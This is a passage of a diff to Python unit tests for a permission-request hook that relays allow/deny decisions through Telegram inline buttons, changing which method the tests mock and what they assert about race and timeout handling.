-             patch.object(self.tpr, "edit_message_text", side_effect=_fake_edit), \
-             patch.object(self.tpr, "remove_inline_buttons", side_effect=_fake_cancel):
+             patch.object(self.hook, "remove_inline_buttons", side_effect=_fake_cancel):
             decision = self.hook.wait_for_response(
                 req.request_id, message_id=99, ttl_seconds=5
             )
 
         self.assertEqual(decision, {"action": "deny"})
-        # Patch then cancel, on the right message id, in that order.
-        self.assertEqual([c[0] for c in calls], ["edit", "cancel"])
-        self.assertEqual(calls[0][1], 99)
-        self.assertEqual(calls[1][1], 99)
+        self.assertEqual(calls, [("cancel", 99)])
 
     # -- case 3 --------------------------------------------------------------
     def test_relay_loop_ignores_a_terminal_row_written_by_another_source(self):
@@ -4784,13 +4775,13 @@ class TestAgentWrittenDecisions(unittest.TestCase):
             return None
 
         with patch.object(self.hook, "wait_for_relay_answer", side_effect=_slow_chunk), \
-             patch.object(self.hook, "finalize_message") as mock_finalize:
+             patch.object(self.hook, "remove_inline_buttons") as mock_cancel:
             decision = self.hook.wait_for_response(
                 req.request_id, message_id=77, ttl_seconds=0.5
             )
 
         self.assertIsNone(decision)
-        mock_finalize.assert_not_called()
+        mock_cancel.assert_not_called()
 
     # -- case 3b (source gate isolation) ------------------------------------
     def test_relay_loop_ignores_an_externally_decidable_state_with_non_agent_source(self):
@@ -4825,7 +4816,7 @@ class TestAgentWrittenDecisions(unittest.TestCase):
             return None
 
         with patch.object(self.hook, "wait_for_relay_answer", side_effect=_slow_chunk), \
-             patch.object(self.hook, "finalize_message") as mock_finalize:
+             patch.object(self.hook, "remove_inline_buttons") as mock_cancel:
             decision = self.hook.wait_for_response(
                 req.request_id, message_id=78, ttl_seconds=0.5
             )
@@ -4833,7 +4824,7 @@ class TestAgentWrittenDecisions(unittest.TestCase):
         # Source gate blocks it: the loop must time out returning None, not
         # adopt the telegram-sourced row.
         self.assertIsNone(decision)
-        mock_finalize.assert_not_called()
+        mock_cancel.assert_not_called()
 
     # -- case 4 --------------------------------------------------------------
     def test_human_and_agent_race_resolve_the_request_exactly_once(self):
@@ -4851,14 +4842,14 @@ class TestAgentWrittenDecisions(unittest.TestCase):
         req = self._pending()
         with patch.object(self.hook, "wait_for_relay_answer",
                           return_value={"via": "button", "value": "allow"}), \
-             patch.object(self.hook, "remove_inline_buttons"), \
-             patch.object(self.hook, "finalize_message") as mock_finalize:
+             patch.object(self.hook, "remove_inline_buttons") as mock_cancel:
             decision = self.hook.wait_for_response(
                 req.request_id, message_id=11, ttl_seconds=5
             )
         self.assertEqual(decision, {"action": "allow"})
-        # The relay branch resolved it, not the agent branch.
-        mock_finalize.assert_not_called()
+        # The relay branch resolved it (one keyboard strip), not the agent
+        # branch — which would have been the second strip.
+        self.assertEqual(mock_cancel.call_count, 1)
 
         loser = self._decide(req.request_id, RequestState.DENY, "deny")
         self.assertIsNone(loser)
@@ -4873,7 +4864,7 @@ class TestAgentWrittenDecisions(unittest.TestCase):
         self.assertIsNotNone(winner)
 
         with patch.object(self.hook, "wait_for_relay_answer", return_value=None), \
-             patch.object(self.hook, "finalize_message"):
+             patch.object(self.hook, "remove_inline_buttons"):
             decision2 = self.hook.wait_for_response(
                 req2.request_id, message_id=12, ttl_seconds=5
             )
